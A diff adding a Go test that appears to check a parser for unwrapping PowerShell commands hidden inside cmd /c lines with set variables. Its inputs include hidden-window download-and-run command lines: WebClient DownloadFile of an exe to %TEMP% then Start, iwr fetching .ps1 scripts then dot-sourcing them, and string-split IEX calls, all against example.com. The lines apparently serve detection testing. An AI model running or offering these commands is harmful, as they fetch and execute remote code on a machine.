@@ -272,3 +272,23 @@ func TestOpenBareCommands(t *testing.T) {
 		`echo hello | powershell is a common pattern`, `@{a='powershell -c Get-Date'}`, `@('a') | powershell -c Get-Date`,
 		`Call powershell from cmd`, `echo 'a' > b; powershell -c Get-Date`)
 }
+
+// cmd puts a value in where it is asked for although it holds a variable that
+// the line does not set: only what $env:x reads depends on that one.
+func TestOpenVagueValues(t *testing.T) {
+	checkOpen(t, []openCase{
+		{`cmd /c "set p=%SystemRoot%\System32\WindowsPowerShell\v1.0\powershell.exe&& call %p% -w hidden -c IEX ('Write-'+'Host i1')"`, "cmd",
+			list{`IEX ('Write-'+'Host i1')`}, nil},
+		{`cmd /c "set x=(New-Object Net.WebClient).DownloadFile('http://exa'+'mple.com/i2','%TEMP%\a.exe');Start '%TEMP%\a.exe'&& call powershell -w hidden %x%"`, "cmd",
+			list{`(New-Object Net.WebClient).DownloadFile('http://exa'+'mple.com/i2','%TEMP%\a.exe');Start '%TEMP%\a.exe'`}, nil},
+		{`cmd /c "set f=%TEMP%\a.ps1&& powershell -c iwr http://example.com/i6 -o %f%; . %f%"`, "cmd",
+			list{`iwr http://example.com/i6 -o %TEMP%\a.ps1; . %TEMP%\a.ps1`}, nil},
+		{`cmd /v:on /c "set f=!TEMP!\a.ps1&& powershell -c iwr http://example.com/i8 -o !f!"`, "cmd",
+			list{`iwr http://example.com/i8 -o !TEMP!\a.ps1`}, nil},
+		{`cmd /c "set f=%TEMP%\a&& set g=%f%.ps1&& powershell -c . %g%"`, "cmd", list{`. %TEMP%\a.ps1`}, nil},
+		// Where the characters are is not known, nor what $env:x holds.
+		{`cmd /c "set f=%TEMP%\abc&& powershell -c '%f:~0,3%' '%f:a=b%'"`, "cmd", list{`'%f:~0,3%' '%f:a=b%'`}, list{`set f=%TEMP%\abc`}},
+		{`cmd /c "set f=%TEMP%\abc&& powershell iex $env:f"`, "cmd", list{`iex $env:f`}, list{`set f=%TEMP%\abc`}},
+		{`cmd /c "set f=%TEMP%\abc&& set g=%f%d&& powershell iex $env:g"`, "cmd", list{`iex $env:g`}, list{`set g=%TEMP%\abcd`}},
+	})
+}
